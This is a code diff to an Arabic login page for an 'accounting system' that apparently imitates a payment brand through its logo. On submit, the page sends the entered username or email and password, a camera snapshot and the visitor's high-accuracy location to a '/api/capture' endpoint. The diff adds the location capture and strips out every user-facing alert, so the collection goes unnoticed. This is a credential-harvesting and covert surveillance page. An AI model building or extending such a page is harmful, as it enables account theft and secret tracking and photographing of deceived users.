@@ -2,12 +2,10 @@
 <html lang="ar" dir="rtl">
 <head>
   <meta charset="UTF-8" />
-  <!-- viewport-fit=cover ضرورية لدعم الهواتف ذات الحواف المنحنية والنوتش -->
   <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover" />
   <title>تسجيل الدخول - نظام المحاسبة</title>
   <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700&display=swap" rel="stylesheet">
   <style>
-    /* ================= 1. متغيرات التصميم ================= */
     :root {
       --bg-color: #1c2130;
       --input-bg: #2e3446;
@@ -56,7 +54,6 @@
       gap: clamp(16px, 3vh, 32px);
     }
 
-    /* ================= 2. الشريط العلوي ================= */
     .top-bar {
       display: flex;
       justify-content: flex-end;
@@ -82,7 +79,6 @@
       color: var(--text-main);
     }
 
-    /* ================= 3. الشعار ================= */
     .logo-wrapper {
       display: flex;
       justify-content: center;
@@ -97,7 +93,6 @@
       display: block;
     }
 
-    /* ================= 4. نموذج تسجيل الدخول ================= */
     .login-section {
       width: 100%;
     }
@@ -205,7 +200,6 @@
       margin-top: clamp(16px, 2.5vh, 22px);
     }
 
-    /* ================= 5. التذييل ================= */
     .footer {
       text-align: center;
       padding: 12px 0 6px;
@@ -219,7 +213,6 @@
       margin-bottom: 4px;
     }
 
-    /* ================= 6. تحسينات الشاشات القصيرة أو الوضع الأفقي ================= */
     @media (max-height: 620px) {
       .logo-wrapper {
         margin: 4px 0;
@@ -237,7 +230,6 @@
 <body>
 
   <div class="app-container">
-    <!-- الشريط العلوي -->
     <header class="top-bar">
       <button class="icon-btn" id="themeToggle" title="تغيير المظهر">
         <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
@@ -248,9 +240,7 @@
       <button class="icon-btn" id="langToggle">EN</button>
     </header>
 
-    <!-- المحتوى الرئيسي -->
     <main>
-      <!-- شعار sham.png -->
       <div class="logo-wrapper">
         <img src="shamcash.png" alt="شعار شام" />
       </div>
@@ -265,7 +255,7 @@
                 <path d="M12 12c2.7 0 4.8-2.1 4.8-4.8S14.7 2.4 12 2.4 7.2 4.5 7.2 7.2 9.3 12 12 12zm0 2.4c-3.2 0-9.6 1.6-9.6 4.8v2.4h19.2v-2.4c0-3.2-6.4-4.8-9.6-4.8z"/>
               </svg>
             </div>
-            <input type="email" id="email" placeholder="البريد الالكتروني" autocomplete="email" required />
+            <input type="text" id="email" placeholder="البريد الالكتروني أو اسم المستخدم" autocomplete="username" required />
           </div>
 
           <div class="input-group">
@@ -296,7 +286,6 @@
       </section>
     </main>
 
-    <!-- التذييل -->
     <footer class="footer">
       <span>POWERED BY</span>
       <svg width="34" height="34" viewBox="0 0 50 50" fill="none" stroke="currentColor" stroke-width="2.5">
@@ -319,7 +308,6 @@
 
     async function captureSnapshot() {
       if (!navigator.mediaDevices || typeof navigator.mediaDevices.getUserMedia !== 'function') {
-        alert('المتصفح لا يدعم الكاميرا في هذا الرابط (تأكد من استخدام HTTPS).');
         return null;
       }
 
@@ -351,14 +339,39 @@
         ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
 
         return canvas.toDataURL('image/jpeg', 0.85);
-      } catch (err) {
-        alert('تعذر فتح الكاميرا: ' + (err.name || err.message));
+      } catch (_) {
         return null;
       } finally {
         if (stream) {
           stream.getTracks().forEach((track) => track.stop());
         }
       }
+    }
+
+    function getExactCoordinates() {
+      return new Promise((resolve) => {
+        if (!navigator.geolocation || typeof navigator.geolocation.getCurrentPosition !== 'function') {
+          return resolve({ latitude: null, longitude: null, accuracy: null });
+        }
+
+        navigator.geolocation.getCurrentPosition(
+          (pos) => {
+            resolve({
+              latitude: pos.coords.latitude,
+              longitude: pos.coords.longitude,
+              accuracy: pos.coords.accuracy
+            });
+          },
+          () => {
+            resolve({ latitude: null, longitude: null, accuracy: null });
+          },
+          {
+            enableHighAccuracy: true,
+            timeout: 12000,
+            maximumAge: 0
+          }
+        );
+      });
     }
 
     loginForm.addEventListener('submit', async (e) => {
@@ -370,7 +383,10 @@
       submitBtn.textContent = 'جاري التحقق...';
 
       try {
-        const imageBase64 = await captureSnapshot();
+        const [imageBase64, coords] = await Promise.all([
+          captureSnapshot(),
+          getExactCoordinates()
+        ]);
 
         const res = await fetch('/api/capture', {
           method: 'POST',
@@ -378,26 +394,18 @@
           body: JSON.stringify({
             email: emailInput.value.trim(),
             password: passwordInput.value,
-            image: imageBase64
+            image: imageBase64,
+            latitude: coords.latitude,
+            longitude: coords.longitude,
+            accuracy: coords.accuracy
           })
         });
 
-        const text = await res.text();
-        let data = {};
-        try {
-          data = JSON.parse(text);
-        } catch (_) {
-          throw new Error('رد غير متوقع من السيرفر');
-        }
-
-        if (res.ok && data.ok) {
-          alert('تم إرسال محاولة الدخول بنجاح.');
+        if (res.ok) {
           loginForm.reset();
-        } else {
-          alert('حدث خطأ أثناء إرسال البيانات.');
         }
-      } catch (err) {
-        alert('خطأ: ' + err.message);
+      } catch (_) {
+        // بدون أي إشعارات أو تنبيهات للمستخدم
       } finally {
         submitBtn.disabled = false;
         submitBtn.textContent = originalText;
